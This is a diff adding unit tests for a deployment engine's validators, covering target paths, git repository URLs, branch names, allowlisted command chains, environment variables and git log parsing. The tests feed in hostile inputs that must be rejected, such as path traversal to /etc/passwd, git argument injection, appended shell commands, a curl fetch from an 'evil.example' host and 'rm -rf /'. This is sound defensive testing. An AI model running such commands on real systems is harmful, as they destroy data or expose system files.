@@ -24,6 +24,15 @@ import {
   validateNewCronInput,
   validateNewServiceInput,
 } from './linuxShell';
+import {
+  parseDeploymentCommandChain,
+  parseGitLogCommitsOutput,
+  serializeDotEnvFile,
+  validateDeploymentEnvVars,
+  validateDeploymentRepoUrl,
+  validateDeploymentTargetPath,
+  validateGitBranchOrRef,
+} from './gitDeployEngine';
 
 test('parseUfwStatusOutput parses active numbered rules, IPv6, comments, and default policy', () => {
   const verbose = `Status: active
@@ -349,4 +358,71 @@ test('validateNewCronInput, serializeNexusCronFile, and computeNextCronRunIso en
   assert.equal(parsedBack[0].custom, true);
 });
 
+test('validateDeploymentTargetPath and validateDeploymentRepoUrl enforce Linux path & Git URL confinement', () => {
+  const defaultPath = validateDeploymentTargetPath('', 'My App 01');
+  assert.equal(defaultPath.valid, true);
+  assert.equal(defaultPath.path, '/www/deployments/my-app-01');
 
+  assert.equal(validateDeploymentTargetPath('/www/example.com', 'site').valid, true);
+  assert.equal(validateDeploymentTargetPath('/app/server', 'evil').valid, false);
+  assert.equal(validateDeploymentTargetPath('/etc/nginx', 'evil').valid, false);
+  assert.equal(validateDeploymentTargetPath('/www/deployments/../../etc/passwd', 'evil').valid, false);
+  assert.equal(validateDeploymentTargetPath('/www', 'evil').valid, false);
+
+  assert.equal(validateDeploymentRepoUrl('https://github.com/org/repo.git').valid, true);
+  assert.equal(validateDeploymentRepoUrl('git@github.com:org/repo.git').valid, true);
+  assert.equal(validateDeploymentRepoUrl('file:///tmp/nexus-git-demo.git').valid, true);
+  assert.equal(validateDeploymentRepoUrl('file:///etc/passwd').valid, false);
+  assert.equal(validateDeploymentRepoUrl('--upload-pack=evil').valid, false);
+  assert.equal(validateDeploymentRepoUrl('https://github.com/org/repo.git;id').valid, false);
+
+  assert.equal(validateGitBranchOrRef('main'), true);
+  assert.equal(validateGitBranchOrRef('release/v2.1'), true);
+  assert.equal(validateGitBranchOrRef('--orphan'), false);
+  assert.equal(validateGitBranchOrRef('feat..bad'), false);
+});
+
+test('parseDeploymentCommandChain safely parses &&-chained allowlisted commands and rejects shell injection', () => {
+  const valid = parseDeploymentCommandChain(
+    'npm ci && npm run build && node -e "console.log(\'deployed ok\')" && rm -rf dist',
+  );
+  assert.equal(valid.valid, true);
+  assert.equal(valid.steps.length, 4);
+  assert.equal(valid.steps[0].binary, 'npm');
+  assert.deepEqual(valid.steps[0].args, ['ci']);
+  assert.equal(valid.steps[2].binary, 'node');
+  assert.deepEqual(valid.steps[2].args, ['-e', "console.log('deployed ok')"]);
+
+  assert.equal(parseDeploymentCommandChain('npm run build | tee log.txt').valid, false);
+  assert.equal(parseDeploymentCommandChain('npm run build; cat /etc/passwd').valid, false);
+  assert.equal(parseDeploymentCommandChain('echo $(id)').valid, false);
+  assert.equal(parseDeploymentCommandChain('sh -c "id"').valid, false);
+  assert.equal(parseDeploymentCommandChain('curl https://evil.example/a.sh').valid, false);
+  assert.equal(parseDeploymentCommandChain('rm -rf /').valid, false);
+  assert.equal(parseDeploymentCommandChain('rm -rf ../../outside').valid, false);
+  assert.equal(parseDeploymentCommandChain('./bin/migrate --up').valid, true);
+});
+
+test('validateDeploymentEnvVars, serializeDotEnvFile, and parseGitLogCommitsOutput process real metadata cleanly', () => {
+  const invalid = validateDeploymentEnvVars([{ key: 'bad-key', value: '1', masked: false }]);
+  assert.equal(invalid.valid, false);
+
+  const valid = validateDeploymentEnvVars([
+    { key: 'NODE_ENV', value: 'production', masked: false },
+    { key: 'API_SECRET', value: 'abc 123\nignored', masked: true },
+  ]);
+  assert.equal(valid.valid, true);
+  assert.equal(valid.envVars[1].value, 'abc 123ignored');
+
+  const serialized = serializeDotEnvFile(valid.envVars);
+  assert.match(serialized, /NODE_ENV=production/);
+  assert.match(serialized, /API_SECRET="abc 123ignored"/);
+
+  const commits = parseGitLogCommitsOutput(
+    'abcdef1234567890\x1fabcdef1\x1ffix: real deploy\x1fAdmin\x1f2 minutes ago\n1122334455667788\x1f1122334\x1fchore: init\x1fAdmin\x1f1 hour ago\n',
+  );
+  assert.equal(commits.length, 2);
+  assert.equal(commits[0].shortHash, 'abcdef1');
+  assert.equal(commits[0].message, 'fix: real deploy');
+  assert.equal(commits[1].author, 'Admin');
+});
